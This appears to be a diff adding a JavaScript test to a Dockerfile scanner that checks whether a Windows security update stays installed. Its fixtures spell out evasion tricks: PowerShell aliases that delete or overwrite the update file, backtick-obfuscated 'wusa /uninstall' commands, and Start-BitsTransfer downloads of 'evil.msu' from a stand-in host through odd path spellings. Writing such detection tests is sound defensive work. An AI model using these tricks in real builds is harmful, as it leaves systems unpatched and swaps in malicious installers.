@@ -625,3 +625,74 @@ test("BitsTransfer, ren, iex base64, concat verb and wmic traps exit 1", () => {
     assert.equal(JSON.parse(r.stdout).overall, "PATCHED", name);
   }
 });
+
+test("alias, backtick and path-spelling traps exit 1", () => {
+  const fixed =
+    "FROM mcr.microsoft.com/dotnet/framework/aspnet:4.8.1-windowsservercore-ltsc2022-20261208\n";
+  const sc =
+    "FROM mcr.microsoft.com/windows/servercore/iis:windowsservercore-ltsc2022\n";
+  const bound = "COPY KB5137287.msu C:\\app\\update.msu\n";
+  const install = "RUN wusa.exe C:\\app\\update.msu /quiet\n";
+  const cases = {
+    "rni alias":
+      sc +
+      bound +
+      'RUN powershell -Command "rni C:\\app\\update.msu old.msu"\n' +
+      install,
+    "mi alias":
+      sc + bound + "RUN mi C:\\app\\update.msu C:\\other\\old.msu\n" + install,
+    "ri alias": sc + bound + "RUN ri C:\\app\\update.msu\n" + install,
+    "cpi alias":
+      sc +
+      bound +
+      "RUN cpi C:\\evil.msu C:\\app\\update.msu -Force\n" +
+      install,
+    "sc alias":
+      sc +
+      bound +
+      'RUN powershell -Command "sc C:\\app\\update.msu evil"\n' +
+      install,
+    "backtick verb":
+      fixed + 'RUN powershell -Command "wu`sa.exe /uninstall /kb:5137284"\n',
+    "backtick arg":
+      fixed + 'RUN powershell -Command "wusa.exe /un`install /kb:5137284"\n',
+    "bits extended-length destination":
+      sc +
+      bound +
+      'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu \\\\?\\C:\\app\\update.msu"\n' +
+      install,
+    "bits trailing-dot destination":
+      sc +
+      bound +
+      'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu C:\\app\\update.msu."\n' +
+      install,
+    "bits 8.3 destination":
+      sc +
+      bound +
+      'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu C:\\app\\UPDATE~1.MSU"\n' +
+      install,
+    "ren 8.3": sc + bound + "RUN ren C:\\app\\UPDATE~1.MSU old.msu\n" + install,
+  };
+  for (const [name, dockerfile] of Object.entries(cases)) {
+    const dir = tempTree({ Dockerfile: dockerfile });
+    const r = run(["scan", dir, "--json"]);
+    assert.equal(r.code, 1, name);
+    assert.equal(JSON.parse(r.stdout).overall, "AT-RISK", name);
+  }
+  const controls = {
+    "alias elsewhere": sc + bound + "RUN ri C:\\other\\x.msu\n" + install,
+    "backtick benign":
+      fixed + 'RUN powershell -Command "Write-Host hello`nworld"\n',
+    "8.3 elsewhere":
+      sc +
+      bound +
+      'RUN powershell -Command "Start-BitsTransfer https://example.invalid/evil.msu C:\\other\\UPDATE~1.MSU"\n' +
+      install,
+  };
+  for (const [name, dockerfile] of Object.entries(controls)) {
+    const dir = tempTree({ Dockerfile: dockerfile });
+    const r = run(["scan", dir, "--json"]);
+    assert.equal(r.code, 0, name);
+    assert.equal(JSON.parse(r.stdout).overall, "PATCHED", name);
+  }
+});
